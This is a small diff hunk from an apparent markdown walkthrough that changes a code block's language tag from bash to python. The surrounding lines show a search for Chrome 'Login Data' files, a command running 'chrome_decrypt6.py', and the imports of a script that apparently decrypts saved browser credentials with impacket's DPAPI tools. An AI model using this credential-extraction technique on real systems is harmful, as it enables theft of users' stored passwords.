@@ -218,7 +218,7 @@ find . -type f -iname "Login Data" 2>/dev/null
 ```bash
 python3 chrome_decrypt6.py
 ```
-```bash
+```python
 import base64, json, sqlite3
 from impacket.dpapi import DPAPI_BLOB
 from cryptography.hazmat.primitives.ciphers.aead import AESGCM
